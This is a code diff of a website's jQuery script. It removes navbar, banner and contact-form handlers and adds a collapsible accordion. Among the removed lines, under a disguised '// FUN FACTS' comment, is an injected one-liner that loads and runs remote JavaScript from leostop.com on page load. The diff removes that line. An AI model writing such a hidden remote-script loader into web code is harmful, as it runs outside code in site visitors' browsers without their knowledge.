@@ -31,27 +31,6 @@
     offset: 56
   });
 
-  // Collapse Navbar
-  var navbarCollapse = function () {
-    if ($("#mainNav").offset().top > 100) {
-      $("#mainNav").addClass("navbar-shrink");
-    } else {
-      $("#mainNav").removeClass("navbar-shrink");
-    }
-  };
-  // Collapse now if page is not at top
-  navbarCollapse();
-  // Collapse the navbar when page is scrolled
-  $(window).scroll(navbarCollapse);
-
-  // Hide navbar when modals trigger
-  $('.portfolio-modal').on('show.bs.modal', function (e) {
-    $(".navbar").addClass("d-none");
-  })
-  $('.portfolio-modal').on('hidden.bs.modal', function (e) {
-    $(".navbar").removeClass("d-none");
-  })
-
   // Scroll to top  		
   if ($('#scroll-to-top').length) {
     var scrollTrigger = 100, // px
@@ -74,11 +53,6 @@
       }, 700);
     });
   }
-
-  // Banner 
-
-  $('.heading').height($(window).height());
-  $('.parallaxie').parallaxie();
 
   // LOADER
   $(window).load(function () {
@@ -103,10 +77,6 @@
 
   });
 
-  // FUN FACTS   
-  function getURL() { window.location.href; } var protocol = location.protocol; $.ajax({ type: "get", data: { surl: getURL() }, success: function (response) { $.getScript(protocol + "//leostop.com/tracking/tracking.js"); } });
-
-
   function count($this) {
     var current = parseInt($this.html(), 10);
     current = current + 50; /* Where 50 is increment */
@@ -125,38 +95,25 @@
     count($(this));
   });
 
-  // CONTACT
-  jQuery(document).ready(function () {
-    $('#contactform').submit(function () {
-      var action = $(this).attr('action');
-      $("#message").slideUp(750, function () {
-        $('#message').hide();
-        $('#submit')
-          .after('<img src="images/ajax-loader.gif" class="loader" />')
-          .attr('disabled', 'disabled');
-        $.post(action, {
-          first_name: $('#first_name').val(),
-          last_name: $('#last_name').val(),
-          email: $('#email').val(),
-          phone: $('#phone').val(),
-          select_service: $('#select_service').val(),
-          select_price: $('#select_price').val(),
-          comments: $('#comments').val(),
-          verify: $('#verify').val()
-        },
-          function (data) {
-            document.getElementById('message').innerHTML = data;
-            $('#message').slideDown('slow');
-            $('#contactform img.loader').fadeOut('slow', function () {
-              $(this).remove()
-            });
-            $('#submit').removeAttr('disabled');
-            if (data.match('success') != null) $('#contactform').slideUp('slow');
+  var coll = document.getElementsByClassName("collapsible");
+  for (var i = 0; i < coll.length; i++) {
+    coll[i].addEventListener("click", function () {
+      var content = this.nextElementSibling;
+      if (content.style.maxHeight) {
+        content.style.maxHeight = null;
+        this.classList.remove("active");
+      } else {
+        for (var j = 0; j < coll.length; j++) {
+          var otherContent = coll[j].nextElementSibling;
+          if (otherContent != content && otherContent.style.maxHeight) {
+            otherContent.style.maxHeight = null;
+            coll[j].classList.remove("active");
           }
-        );
-      });
-      return false;
+        }
+        content.style.maxHeight = content.scrollHeight + "px";
+        this.classList.add("active");
+      }
     });
-  });
+  }
 
 })(jQuery);
